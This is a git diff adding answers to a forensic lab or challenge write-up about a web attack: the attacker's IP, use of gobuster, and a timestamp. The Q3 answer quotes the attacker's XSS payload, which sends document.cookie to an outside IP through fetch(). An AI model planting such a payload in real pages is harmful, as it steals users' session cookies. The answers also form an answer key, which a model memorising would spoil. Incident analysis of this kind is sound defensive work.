@@ -28,13 +28,25 @@ Ans: `111.224.180.128`
 
 # Q2: The attacker used a directory brute-forcing tool to discover hidden paths. Which tool did the attacker use to perform the brute-forcing?
 
+<img width="926" height="250" alt="image" src="https://github.com/user-attachments/assets/b0b5b0ac-25d6-4c1d-b2c6-1e0ed0fdf0f3" />
 
+Ans: `gobuster`
 
+# Q3: Cross-Site Scripting (XSS) allows attackers to inject malicious scripts into web pages viewed by users. Can you specify the XSS payload that the attacker used to compromise the integrity of the web application?
 
+<img width="1094" height="198" alt="image" src="https://github.com/user-attachments/assets/57246892-905d-460b-848c-c4c310a57404" />
 
+<img width="865" height="806" alt="image" src="https://github.com/user-attachments/assets/112e073a-ba32-4509-b32c-5931e4ae166b" />
 
+Ans: `<script>fetch('http://111.224.180.128/' + document.cookie);</script>`
 
+# Q4: Pinpointing the exact moment an admin user encounters the injected malicious script is crucial for understanding the timeline of a security breach. Can you provide the UTC timestamp when the admin user first visited the page containing the injected malicious script?
 
+<img width="800" height="240" alt="image" src="https://github.com/user-attachments/assets/8695cd6e-045c-44a2-9b9c-1a5d5c0b6ab4" />
+
+<img width="913" height="777" alt="image" src="https://github.com/user-attachments/assets/d1e3df61-240f-4c82-b27c-6b91de082019" />
+
+Ans: `2024-03-29 12:09`
 
 
 
